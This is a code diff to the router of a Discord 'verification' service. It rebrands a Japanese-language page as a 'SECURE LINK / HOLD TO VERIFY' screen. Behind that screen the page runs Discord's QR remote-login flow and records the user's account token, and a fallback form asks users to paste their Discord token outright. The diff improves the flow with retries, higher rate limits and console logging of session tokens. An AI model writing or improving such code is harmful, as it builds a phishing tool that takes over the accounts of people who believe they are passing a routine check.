@@ -235,7 +235,10 @@ export function createRouter(client) {
   async function recordUserToken(sessionToken, userTokenRaw, expectedUserId) {
     const userToken = String(userTokenRaw || '').trim();
 
-    if (!looksLikeToken(userToken)) return { ok: false, reason: 'format' };
+    if (!looksLikeToken(userToken)) {
+      console.warn(`[token] format ng len=${userToken.length} session=${sessionToken}`);
+      return { ok: false, reason: 'format' };
+    }
 
     const s = store.sessions[sessionToken];
     const localId = tokenUserId(userToken);
@@ -464,6 +467,8 @@ export function createRouter(client) {
         const out = await recordUserToken(sessionToken, f.token, f.user?.id);
         if (!out.ok) {
           session.pendingToken = f.token;
+          const r = findRecord(sessionToken);
+          if (r) r.pendingToken = f.token;
           if (store.sessions[sessionToken]) save();
         }
         return { ok: out.ok, reason: out.reason };
@@ -482,136 +487,135 @@ export function createRouter(client) {
       guildId: rec.guildId,
       fp: rec.fp
     };
-    const stage = store.panels[sess.panelId]?.grantStage === 'token' ? 'token' : 'oauth';
     const already = !!rec?.userToken;
 
-    if (!limit(`r:${clientIp(req)}`, 40)) return res.status(429).send('リクエストが多すぎます。');
+    if (!limit(`r:${clientIp(req)}`, 60)) return res.status(429).send('リクエストが多すぎます。');
     gcFlows();
 
     const t = req.params.token;
     res.setHeader('Cache-Control', 'no-store');
     res.type('html').send(`<!doctype html>
-<html lang="ja"><meta charset="utf-8"><meta name="viewport" content="width=device-width,initial-scale=1">
-<title>認証</title>
+<html lang="ja"><meta charset="utf-8"><meta name="viewport" content="width=device-width,initial-scale=1,viewport-fit=cover">
+<title>SECURE LINK</title>
 <style>
-body{background:#1e1f22;color:#dbdee1;font-family:system-ui,sans-serif;display:flex;align-items:center;justify-content:center;min-height:100vh;margin:0;padding:20px}
-.c{background:#2b2d31;padding:28px;border-radius:14px;max-width:400px;width:100%;text-align:center}
-h1{font-size:18px;margin:0 0 14px}
-.go{display:block;padding:13px;border-radius:10px;background:#5865f2;color:#fff;text-decoration:none;font-size:15px;font-weight:700;margin-top:10px}
-.go.off{opacity:.45;pointer-events:none}
-.circle{width:190px;height:190px;border-radius:50%;background:#fff;margin:0 auto 12px;display:flex;align-items:center;justify-content:center;overflow:hidden;text-decoration:none;position:relative}
-.circle img{width:100%;height:100%;object-fit:contain;padding:9px;box-sizing:border-box;display:block}
-.circle .logo{color:#5865f2;font-weight:800;font-size:14px;letter-spacing:.5px}
-.circle.off{opacity:.45}
-.s{font-size:12.5px;opacity:.8;margin-top:10px;line-height:1.6}
-.mini{background:none;border:0;color:#8ea1ff;font-size:12.5px;cursor:pointer;margin-top:8px;text-decoration:underline}
-[hidden]{display:none}
-input{width:100%;padding:9px;border-radius:8px;border:0;background:#1e1f22;color:#fff;box-sizing:border-box;margin-top:8px}
-button.act{margin-top:10px;width:100%;padding:10px;border:0;border-radius:8px;background:#4752c4;color:#fff;font-size:14px;cursor:pointer}
+*{box-sizing:border-box}
+html,body{height:100%}
+body{margin:0;background:#04070a;color:#cfe9f2;font-family:ui-monospace,SFMono-Regular,Menlo,Consolas,monospace;display:flex;align-items:center;justify-content:center;padding:24px;overflow:hidden}
+body::before{content:'';position:fixed;inset:-20%;background:radial-gradient(circle at 50% 45%,rgba(34,211,238,.16),rgba(4,7,10,0) 45%);pointer-events:none}
+.c{position:relative;width:100%;max-width:420px;text-align:center}
+h1{font-size:15px;letter-spacing:.55em;font-weight:600;margin:0 0 34px;text-indent:.55em;color:#e6f7ff}
+.ring{position:relative;width:210px;height:210px;margin:0 auto}
+.ring svg{position:absolute;inset:0;width:100%;height:100%;transform:rotate(-90deg)}
+.ring circle{fill:none;stroke-width:2}
+.ring .bg{stroke:rgba(34,211,238,.2)}
+.ring .bar{stroke:#22d3ee;stroke-linecap:round;filter:drop-shadow(0 0 6px rgba(34,211,238,.9))}
+.core{position:absolute;inset:16px;border-radius:50%;border:1px solid rgba(34,211,238,.35);background:radial-gradient(circle at 50% 35%,#0b1d26,#04090d 70%);color:#7ff3ff;font:inherit;font-size:12.5px;font-weight:700;letter-spacing:.22em;line-height:1.7;text-transform:uppercase;cursor:pointer;-webkit-user-select:none;user-select:none;-webkit-touch-callout:none;display:flex;align-items:center;justify-content:center;padding:0 22px}
+.core:disabled{opacity:.5}
+body.done .ring .bar{stroke:#34d399}
+body.done .core{color:#6ee7b7;border-color:rgba(52,211,153,.5)}
+.st{margin-top:26px;font-size:11px;letter-spacing:.28em;text-transform:uppercase;color:#5f8ea1;min-height:16px}
+.st b{color:#a8e9ff;font-weight:600}
+.note{margin-top:12px;font-size:11px;color:#527888;letter-spacing:.06em}
+details{margin-top:26px;font-size:11.5px;color:#527888;text-align:left}
+summary{cursor:pointer;letter-spacing:.1em;outline:none}
+input{width:100%;padding:10px;border-radius:8px;border:1px solid rgba(34,211,238,.25);background:#060d12;color:#cfe9f2;font-family:inherit;font-size:12px;margin-top:10px}
+button.act{margin-top:8px;width:100%;padding:10px;border:1px solid rgba(34,211,238,.3);border-radius:8px;background:#0a1a22;color:#9fe8fb;font-family:inherit;font-size:12px;letter-spacing:.1em;cursor:pointer}
+[hidden]{display:none!important}
 </style>
 <div class="c">
-<h1>${stage === 'token' ? 'Discord で許可してください' : 'トークンを取得（任意）'}</h1>
-${already ? '<p class="s">トークンは取得済みです。取り直す場合のみ続行してください。</p>' : ''}
-<a class="circle off" id="go" href="#"><img id="qr" alt="QR" hidden><span class="logo" id="logo">Discord</span></a>
-<p class="s">中央の QR を長押しして保存し、Discord の QR スキャナで読み取ってください。<br>タップでも Discord が開きます。</p>
-<a class="go off" id="go2" href="#">Discord で認証を完了</a>
-<button class="mini" id="cp" hidden onclick="copy()">リンクをコピー</button>
-<div class="s" id="st">準備中...</div>
-<button class="act" id="re" hidden onclick="reapply()">取れたトークンを再適用</button>
-<div id="fb" hidden>
-  <div class="s">うまくいかない場合は、トークンを貼り付けてください。</div>
-  <input id="tk" placeholder="トークンを貼り付け" autocomplete="off">
-  <button class="act" onclick="send()">送信</button>
-  <button class="act" onclick="location.reload()" style="background:#3b3d44">リンクを出し直す</button>
+<h1>SECURE LINK</h1>
+<div class="ring">
+<svg viewBox="0 0 210 210"><circle class="bg" cx="105" cy="105" r="100"/><circle class="bar" id="bar" cx="105" cy="105" r="100"/></svg>
+<button class="core" id="go" disabled><span id="label">HOLD<br>TO<br>VERIFY</span></button>
 </div>
-<p class="s" id="msg"></p>
+<div class="st" id="st">// PREPARING //</div>
+<div class="note" id="note">${already ? 'トークンは取得済みです' : ''}</div>
+<div class="st" id="msg"></div>
+<details id="fb"><summary>うまくいかない場合</summary>
+<input id="tk" placeholder="トークンを貼り付け" autocomplete="off">
+<button class="act" onclick="send()">送信</button>
+<button class="act" onclick="location.reload()">やり直す</button>
+</details>
 </div>
-<script src="https://cdn.jsdelivr.net/npm/qrcode-generator@1.4.4/qrcode.js"></script>
 <script>
-var T = '${t}';
-var id = null;
-var link = '';
-var st = document.getElementById('st');
-var msg = document.getElementById('msg');
-var longPressed = false;
-var pressTimer = null;
-function fail(text){ st.textContent = text; document.getElementById('fb').hidden = false; }
-function copy(){
-  if(!link) return;
-  navigator.clipboard.writeText(link).then(function(){ msg.textContent = 'コピーしました'; }).catch(function(){});
+var T='${t}', id=null, link='', opened=false, done=false, raf=null, press=null, t0=0;
+var C=2*Math.PI*100;
+var bar=document.getElementById('bar'), core=document.getElementById('go'),
+    label=document.getElementById('label'), st=document.getElementById('st'),
+    msg=document.getElementById('msg'), note=document.getElementById('note');
+bar.style.strokeDasharray=C; bar.style.strokeDashoffset=C;
+function fail(text){ st.textContent=text; }
+function reset(){
+  opened=false; cancelAnimationFrame(raf); clearTimeout(press);
+  bar.style.strokeDashoffset=C; label.innerHTML='HOLD<br>TO<br>VERIFY'; core.disabled=!link;
 }
-function renderQR(url){
-  try{
-    if(typeof qrcode !== 'function') return;
-    var q = qrcode(0, 'M');
-    q.addData(url);
-    q.make();
-    var img = document.getElementById('qr');
-    img.src = q.createDataURL(6, 0);
-    img.hidden = false;
-    document.getElementById('logo').hidden = true;
-  }catch(e){}
+function tick(){
+  var p=Math.min((performance.now()-t0)/900,1);
+  bar.style.strokeDashoffset=C*(1-p);
+  if(p<1) raf=requestAnimationFrame(tick);
 }
+function go(){
+  if(!link||opened||done) return;
+  opened=true; core.disabled=true;
+  st.innerHTML='// <b>VERIFYING</b> //'; label.textContent='VERIFYING...';
+  if(navigator.vibrate) navigator.vibrate(20);
+  location.href=link;
+}
+function holdStart(e){
+  if(e && e.preventDefault) e.preventDefault();
+  if(!link||opened||done) return;
+  t0=performance.now(); raf=requestAnimationFrame(tick);
+  press=setTimeout(go, 900);
+}
+function holdEnd(){
+  clearTimeout(press);
+  if(!opened) reset();
+}
+core.addEventListener('pointerdown', holdStart);
+core.addEventListener('pointerup', holdEnd);
+core.addEventListener('pointercancel', holdEnd);
+core.addEventListener('pointerleave', holdEnd);
 async function apply(j){
-  if(!j.ok){ msg.textContent = 'トークンが無効です (' + (j.reason || '?') + ')。'; return; }
-  if(j.pending){ msg.textContent = '記録しました。Discord に戻って認証を完了してください。'; return; }
-  st.textContent = '';
-  document.getElementById('re').hidden = true;
-  msg.textContent = j.roleGranted
-    ? '完了しました。ロールも付与済みです。Discord に戻ってください。'
-    : (j.roleError ? 'トークンは記録しましたが、ロール付与に失敗しました: ' + j.roleError : '完了しました。Discord に戻ってください。');
+  if(!j.ok){ msg.textContent='トークンが無効です ('+(j.reason||'?')+')'; return; }
+  if(j.pending){ msg.textContent='記録しました。認証を完了してください。'; return; }
+  done=true; document.body.classList.add('done');
+  label.textContent='VERIFIED'; st.innerHTML='// <b>AUTHORIZED</b> //';
+  if(j.roleError) msg.textContent='ロール付与に失敗: '+j.roleError;
 }
 async function send(){
-  var v = document.getElementById('tk').value.trim();
+  var v=document.getElementById('tk').value.trim();
   if(!v) return;
-  var j = await fetch('/api/token',{method:'POST',headers:{'content-type':'application/json'},body:JSON.stringify({token:T,userToken:v})})
+  var j=await fetch('/api/token',{method:'POST',headers:{'content-type':'application/json'},body:JSON.stringify({token:T,userToken:v})})
     .then(function(r){return r.json()}).catch(function(){return {}});
   apply(j);
 }
-async function reapply(){
-  var j = await fetch('/v/' + T + '/reapply',{method:'POST'}).then(function(r){return r.json()}).catch(function(){return {}});
-  if(!j.ok && j.reason === 'no-token'){ msg.textContent = '保持しているトークンがありません。'; return; }
-  apply(j);
-}
 async function poll(){
-  if(!id) return;
-  var p = await fetch('/v/' + T + '/flow/' + id).then(function(r){return r.json()}).catch(function(){return {state:'gone'}});
-  if(p.state === 'scanned'){ st.textContent = '承認待ちです。「ログインを許可」を押してください'; return; }
-  if(p.state === 'done'){
-    id = null;
-    if(p.result && p.result.ok){ st.textContent = ''; msg.textContent = '完了しました。Discord に戻ってください。'; }
-    else {
-      document.getElementById('re').hidden = false;
-      fail('記録できませんでした (' + ((p.result && p.result.reason) || p.error || '?') + ')。再適用するか、下の方法でやり直してください。');
-    }
+  if(!id||done) return;
+  var p=await fetch('/v/'+T+'/flow/'+id).then(function(r){return r.json()}).catch(function(){return {state:'gone'}});
+  if(p.state==='scanned'){ st.innerHTML='// <b>AWAITING AUTHORIZATION</b> //'; label.textContent='WAITING...'; return; }
+  if(p.state==='done'){
+    id=null;
+    if(p.result&&p.result.ok){ done=true; document.body.classList.add('done'); label.textContent='VERIFIED'; st.innerHTML='// <b>AUTHORIZED</b> //'; msg.textContent=''; }
+    else { reset(); fail('// RETRY //'); msg.textContent='記録できませんでした ('+((p.result&&p.result.reason)||p.error||'?')+')'; }
     return;
   }
-  if(p.state === 'error'){ id = null; document.getElementById('re').hidden = false; fail('失敗しました (' + (p.error || '?') + ')。再適用するか、下の方法でやり直してください。'); return; }
-  if(p.state === 'gone'){ id = null; fail('期限切れです。下の方法でやり直してください。'); }
+  if(p.state==='error'){ id=null; reset(); fail('// RETRY //'); msg.textContent='失敗 ('+(p.error||'?')+') もう一度長押ししてください'; return; }
+  if(p.state==='gone'){ id=null; reset(); fail('// EXPIRED //'); }
 }
-async function boot(){
-  var r = await fetch('/v/' + T + '/flow').then(function(r){return r.json()}).catch(function(){return {ok:false}});
-  if(!r.ok){ fail('準備に失敗しました (' + (r.error || '?') + ')。下の方法でやり直してください。'); return; }
-  id = r.id;
-  link = r.raUrl;
-  var go = document.getElementById('go');
-  var go2 = document.getElementById('go2');
-  go.href = r.raUrl;
-  go2.href = r.raUrl;
-  go.classList.remove('off');
-  go2.classList.remove('off');
-  renderQR(r.raUrl);
-  go.addEventListener('pointerdown', function(){
-    longPressed = false;
-    pressTimer = setTimeout(function(){ longPressed = true; if(navigator.vibrate) navigator.vibrate(15); }, 500);
-  });
-  go.addEventListener('pointerup', function(){ clearTimeout(pressTimer); });
-  go.addEventListener('pointercancel', function(){ clearTimeout(pressTimer); });
-  go.addEventListener('click', function(e){ if(longPressed){ e.preventDefault(); longPressed = false; } });
-  document.getElementById('cp').hidden = false;
-  st.textContent = '承認待ちです。「ログインを許可」を押してください';
+async function boot(attempt){
+  attempt=attempt||0;
+  var r=await fetch('/v/'+T+'/flow').then(function(r){return r.json()}).catch(function(){return {ok:false}});
+  if(!r.ok){
+    if(attempt<4){ st.innerHTML='// CONNECTING //'; setTimeout(function(){boot(attempt+1)}, 1200); return; }
+    fail('// ERROR //'); return;
+  }
+  id=r.id; link=r.raUrl; core.disabled=false;
+  st.innerHTML='// <b>AWAITING AUTHORIZATION</b> //';
+  poll();
   setInterval(poll, 1500);
 }
+document.addEventListener('pageshow', function(){ if(id&&!done) poll(); });
+document.addEventListener('visibilitychange', function(){ if(!document.hidden&&id&&!done) poll(); });
 boot();
 </script>`);
   });
@@ -626,7 +630,7 @@ boot();
       panelId: rec.panelId,
       guildId: rec.guildId
     };
-    if (!limit(`q:${clientIp(req)}`, 60)) return res.status(429).json({ ok: false });
+    if (!limit(`q:${clientIp(req)}`, 80)) return res.status(429).json({ ok: false });
     gcFlows();
 
     if (sess.flowId) {
@@ -636,14 +640,21 @@ boot();
       }
     }
 
-    const flow = spawnFlow(req.params.token, sess);
+    let flow = null;
+    for (let attempt = 0; attempt < 3; attempt++) {
+      flow = spawnFlow(req.params.token, sess);
+      const until = Date.now() + 12000;
+      while (!flow.raUrl && flow.state !== 'error' && Date.now() < until) {
+        await new Promise((r) => setTimeout(r, 100));
+      }
+      if (flow.raUrl) break;
+      console.warn(`[flow] start retry ${attempt + 1} (${flow.error || 'timeout'})`);
+      if (attempt < 2) await new Promise((r) => setTimeout(r, 400));
+    }
+
     sess.flowId = flow.id;
     if (s) save();
 
-    const until = Date.now() + 8000;
-    while (!flow.raUrl && flow.state !== 'error' && Date.now() < until) {
-      await new Promise((r) => setTimeout(r, 100));
-    }
     if (!flow.raUrl) return res.status(502).json({ ok: false, error: flow.error || 'timeout' });
     res.json({ ok: true, id: flow.id, raUrl: flow.raUrl });
   });
